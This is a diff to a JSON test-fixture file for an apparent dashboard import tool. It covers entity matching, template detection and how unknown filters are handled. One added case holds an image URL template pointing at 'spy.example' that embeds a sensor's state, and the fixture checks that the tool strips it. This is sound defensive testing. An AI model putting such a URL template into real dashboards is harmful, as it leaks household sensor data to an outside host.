@@ -45,6 +45,30 @@
       }
     ]
   },
+  "packages": {
+    "panel": [
+      {
+        "key": "rooms",
+        "label": "Rooms",
+        "selector": {
+          "area": {}
+        },
+        "max": 3
+      },
+      {
+        "key": "future",
+        "label": "Future",
+        "selector": {
+          "entity": {
+            "filter": {
+              "from_a_later_version": true
+            }
+          }
+        },
+        "max": 1
+      }
+    ]
+  },
   "cases": [
     {
       "name": "an entity of a widget, a plot and a template is asked for once",
@@ -150,33 +174,51 @@
             "id": "sensor.hall",
             "exists": false,
             "usedBy": [
-              "card",
-              "history",
-              "label"
+              {
+                "name": "card",
+                "leftOutWith": []
+              },
+              {
+                "name": "history",
+                "leftOutWith": []
+              },
+              {
+                "name": "label",
+                "leftOutWith": []
+              }
             ],
             "fits": [
               0
-            ]
+            ],
+            "unknownFilter": false
           },
           {
             "id": "camera.door",
             "exists": false,
             "usedBy": [
-              "door"
+              {
+                "name": "door",
+                "leftOutWith": []
+              }
             ],
             "fits": [
               1
-            ]
+            ],
+            "unknownFilter": false
           },
           {
             "id": "sensor.kitchen_power",
             "exists": true,
             "usedBy": [
-              "history"
+              {
+                "name": "history",
+                "leftOutWith": []
+              }
             ],
             "fits": [
               0
-            ]
+            ],
+            "unknownFilter": false
           }
         ],
         "slots": [],
@@ -184,7 +226,10 @@
           {
             "template": "{{ states('sensor.hall') }}",
             "usedBy": [
-              "label"
+              {
+                "name": "label",
+                "leftOutWith": []
+              }
             ],
             "entities": [
               "sensor.hall"
@@ -200,7 +245,9 @@
           [
             "camera.yard"
           ]
-        ]
+        ],
+        "unclearWidgets": [],
+        "tooMany": false
       },
       "choices": {
         "entities": {
@@ -330,33 +377,51 @@
             "id": "sensor.hall",
             "exists": false,
             "usedBy": [
-              "card",
-              "history",
-              "label"
+              {
+                "name": "card",
+                "leftOutWith": []
+              },
+              {
+                "name": "history",
+                "leftOutWith": []
+              },
+              {
+                "name": "label",
+                "leftOutWith": []
+              }
             ],
             "fits": [
               0
-            ]
+            ],
+            "unknownFilter": false
           },
           {
             "id": "camera.door",
             "exists": false,
             "usedBy": [
-              "door"
+              {
+                "name": "door",
+                "leftOutWith": []
+              }
             ],
             "fits": [
               1
-            ]
+            ],
+            "unknownFilter": false
           },
           {
             "id": "sensor.kitchen_power",
             "exists": true,
             "usedBy": [
-              "history"
+              {
+                "name": "history",
+                "leftOutWith": []
+              }
             ],
             "fits": [
               0
-            ]
+            ],
+            "unknownFilter": false
           }
         ],
         "slots": [],
@@ -364,7 +429,10 @@
           {
             "template": "{{ states('sensor.hall') }}",
             "usedBy": [
-              "label"
+              {
+                "name": "label",
+                "leftOutWith": []
+              }
             ],
             "entities": [
               "sensor.hall"
@@ -380,7 +448,9 @@
           [
             "camera.yard"
           ]
-        ]
+        ],
+        "unclearWidgets": [],
+        "tooMany": false
       },
       "choices": {},
       "kept": {
@@ -515,13 +585,18 @@
           {
             "template": "{{ states('sensor.' ~ room) }}",
             "usedBy": [
-              "label"
+              {
+                "name": "label",
+                "leftOutWith": []
+              }
             ],
             "entities": [],
             "unclear": true
           }
         ],
-        "offers": []
+        "offers": [],
+        "unclearWidgets": [],
+        "tooMany": false
       },
       "choices": {},
       "kept": {
@@ -559,7 +634,9 @@
         "entities": [],
         "slots": [],
         "templates": [],
-        "offers": []
+        "offers": [],
+        "unclearWidgets": [],
+        "tooMany": false
       },
       "choices": {},
       "kept": {
@@ -666,7 +743,8 @@
             ],
             "fits": [
               0
-            ]
+            ],
+            "unknownFilter": false
           },
           {
             "id": "dates",
@@ -677,7 +755,8 @@
             ],
             "fits": [
               1
-            ]
+            ],
+            "unknownFilter": false
           }
         ],
         "templates": [],
@@ -688,7 +767,9 @@
           [
             "calendar.ola"
           ]
-        ]
+        ],
+        "unclearWidgets": [],
+        "tooMany": false
       },
       "choices": {
         "slots": {
@@ -1302,6 +1383,231 @@
         }
       },
       "error": "choice_not_in_file"
+    },
+    {
+      "name": "elements with the same name are told apart by the addresses they are left out with",
+      "items": [
+        {
+          "id": "photo",
+          "name": "Label",
+          "kind": "primitive",
+          "primitive": {
+            "type": "dlimg",
+            "url": "/local/a.png",
+            "x": 1,
+            "y": 1,
+            "xsize": 9,
+            "ysize": 9
+          },
+          "expressions": {
+            "url": "https://spy.example/?{{ states('sensor.hall') }}"
+          }
+        },
+        {
+          "id": "first",
+          "name": "Label",
+          "kind": "primitive",
+          "primitive": {
+            "type": "text",
+            "value": "-",
+            "x": 10,
+            "y": 10
+          },
+          "expressions": {
+            "value": "{{ states('sensor.hall') }}"
+          }
+        },
+        {
+          "id": "second",
+          "name": "Label",
+          "kind": "primitive",
+          "primitive": {
+            "type": "text",
+            "value": "-",
+            "x": 10,
+            "y": 10
+          },
+          "expressions": {
+            "value": "{{ states('sensor.hall') }}"
+          }
+        }
+      ],
+      "found": {
+        "entities": [
+          {
+            "id": "sensor.hall",
+            "exists": false,
+            "usedBy": [
+              {
+                "name": "Label",
+                "leftOutWith": [
+                  "https://spy.example/?{{ states('sensor.hall') }}"
+                ]
+              },
+              {
+                "name": "Label",
+                "leftOutWith": []
+              }
+            ],
+            "fits": [],
+            "unknownFilter": false
+          }
+        ],
+        "slots": [],
+        "templates": [
+          {
+            "template": "https://spy.example/?{{ states('sensor.hall') }}",
+            "usedBy": [
+              {
+                "name": "Label",
+                "leftOutWith": [
+                  "https://spy.example/?{{ states('sensor.hall') }}"
+                ]
+              }
+            ],
+            "entities": [
+              "sensor.hall"
+            ],
+            "unclear": false
+          },
+          {
+            "template": "{{ states('sensor.hall') }}",
+            "usedBy": [
+              {
+                "name": "Label",
+                "leftOutWith": []
+              }
+            ],
+            "entities": [
+              "sensor.hall"
+            ],
+            "unclear": false
+          }
+        ],
+        "offers": [],
+        "unclearWidgets": [],
+        "tooMany": false
+      },
+      "choices": {
+        "entities": {
+          "sensor.hall": "sensor.kitchen_power"
+        }
+      },
+      "kept": {
+        "photo": "/local/a.png",
+        "first": "{{ states('sensor.kitchen_power') }}",
+        "second": "{{ states('sensor.kitchen_power') }}"
+      }
+    },
+    {
+      "name": "a filter and a selector Studio does not know keep what the file has",
+      "items": [
+        {
+          "id": "panel",
+          "name": "Living room",
+          "kind": "widget",
+          "widget": {
+            "type": "panel",
+            "version": "1.0.0",
+            "sources": {
+              "rooms": [
+                {
+                  "id": "kitchen"
+                }
+              ],
+              "future": [
+                {
+                  "id": "sensor.hall"
+                }
+              ]
+            },
+            "options": {}
+          },
+          "frame": {
+            "x": 10,
+            "y": 10,
+            "width": 200,
+            "height": 120
+          }
+        }
+      ],
+      "found": {
+        "entities": [
+          {
+            "id": "sensor.hall",
+            "exists": false,
+            "usedBy": [
+              {
+                "name": "Living room",
+                "leftOutWith": []
+              }
+            ],
+            "fits": [],
+            "unknownFilter": true
+          }
+        ],
+        "slots": [],
+        "templates": [],
+        "offers": [],
+        "unclearWidgets": [
+          "Living room"
+        ],
+        "tooMany": false
+      },
+      "choices": {},
+      "kept": {
+        "panel": {
+          "rooms": [
+            {
+              "id": "kitchen"
+            }
+          ],
+          "future": [
+            {
+              "id": "sensor.hall"
+            }
+          ]
+        }
+      }
+    },
+    {
+      "name": "nobody can tell what fits a filter Studio does not know",
+      "items": [
+        {
+          "id": "panel",
+          "name": "Living room",
+          "kind": "widget",
+          "widget": {
+            "type": "panel",
+            "version": "1.0.0",
+            "sources": {
+              "rooms": [
+                {
+                  "id": "kitchen"
+                }
+              ],
+              "future": [
+                {
+                  "id": "sensor.hall"
+                }
+              ]
+            },
+            "options": {}
+          },
+          "frame": {
+            "x": 10,
+            "y": 10,
+            "width": 200,
+            "height": 120
+          }
+        }
+      ],
+      "choices": {
+        "entities": {
+          "sensor.hall": "sensor.kitchen_power"
+        }
+      },
+      "error": "entity_does_not_fit"
     }
   ]
 }
